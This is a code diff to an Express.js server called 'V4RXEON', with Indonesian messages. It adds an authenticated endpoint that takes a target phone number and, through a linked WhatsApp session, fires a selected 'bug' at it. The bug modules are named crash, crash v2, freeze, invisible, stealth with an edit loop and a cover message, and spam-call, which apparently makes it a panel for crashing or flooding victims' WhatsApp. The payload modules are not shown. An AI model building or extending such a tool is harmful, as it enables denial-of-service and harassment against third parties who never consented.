@@ -5,8 +5,10 @@ const path = require('path');
 const xeonDb = require('./db/xeon');
 const waManager = require('./wa/manager');
 
+const { xeonStealth } = require('./wa/bugs/xeonstealth');
+
 const app = express();
-app.use(express.json());
+app.use(express.json({ limit: '1mb' }));
 app.use(express.urlencoded({ extended: true }));
 app.use(express.static(path.join(__dirname, 'public')));
 app.use(session({
@@ -15,6 +17,10 @@ app.use(session({
   saveUninitialized: false,
   cookie: { httpOnly: true, maxAge: 7 * 24 * 60 * 60 * 1000 }
 }));
+
+// ============================================
+// AUTH
+// ============================================
 
 app.post('/api/login', async (req, res) => {
   const { username, password } = req.body;
@@ -69,6 +75,10 @@ app.post('/api/logout', (req, res) => {
   req.session.destroy(() => res.json({ ok: true }));
 });
 
+// ============================================
+// SENDERS
+// ============================================
+
 app.get('/api/senders', auth, (req, res) => {
   res.json({ ok: true, senders: waManager.list(req.user.username) });
 });
@@ -85,23 +95,79 @@ app.get('/api/senders/:id/status', auth, (req, res) => {
   res.json({ ok: true, sender: s });
 });
 
+// ============================================
+// BUG EXECUTE
+// ============================================
+
 app.post('/api/bug/execute', auth, async (req, res) => {
-  const { target, bugId, senderId } = req.body;
+  const { target, bugId, senderId, cover } = req.body;
+
+  if (!target || !bugId || !senderId) {
+    return res.status(400).json({ ok: false, msg: 'target, bugId, senderId wajib diisi' });
+  }
+
   const sender = waManager.get(req.user.username, senderId);
   if (!sender || sender.status !== 'connected') {
     return res.status(400).json({ ok: false, msg: 'Sender tidak terhubung' });
   }
+
+  const sock = waManager.getSocket(req.user.username, senderId);
+  if (!sock) {
+    return res.status(400).json({ ok: false, msg: 'Socket sender tidak tersedia' });
+  }
+
+  const jid = target.includes('@') ? target : target + '@s.whatsapp.net';
+
   try {
-    await waManager.send(senderId, target + '@s.whatsapp.net', `[V4RXEON] ${bugId}`);
+    switch (bugId) {
+      case 'xeonstealth':
+        await xeonStealth(sock, jid, { cover: cover || 'ok', editLoop: true, editCount: 3 });
+        break;
+      case 'xeoncrash':
+        await require('./wa/bugs/xeoncrash').xeonCrash(sock, jid);
+        break;
+      case 'xeoninvisible':
+        await require('./wa/bugs/xeoninvisible').xeonInvisible(sock, jid);
+        break;
+      case 'xeonfreeze':
+        await require('./wa/bugs/xeonfreeze').xeonFreeze(sock, jid);
+        break;
+      case 'xeoncrashv2':
+        await require('./wa/bugs/xeoncrashvll').xeonCrashV2(sock, jid);
+        break;
+      case 'xeonspamcall':
+        await require('./wa/bugs/xeonspamcall').xeonSpamCall(sock, jid);
+        break;
+      default:
+        return res.status(400).json({ ok: false, msg: 'bugId tidak dikenal' });
+    }
+
     res.json({ ok: true, target, method: bugId });
   } catch (e) {
     res.status(500).json({ ok: false, msg: e.message });
   }
 });
 
+// ============================================
+// FALLBACK
+// ============================================
+
 app.get('*', (req, res) => {
   res.sendFile(path.join(__dirname, 'public', 'index.html'));
 });
+
+// ============================================
+// ERROR HANDLER
+// ============================================
+
+app.use((err, req, res, next) => {
+  console.error(err);
+  res.status(500).json({ ok: false, msg: err.message });
+});
+
+// ============================================
+// START
+// ============================================
 
 const PORT = process.env.PORT || 3000;
 app.listen(PORT, () => console.log('V4RXEON running on port', PORT));
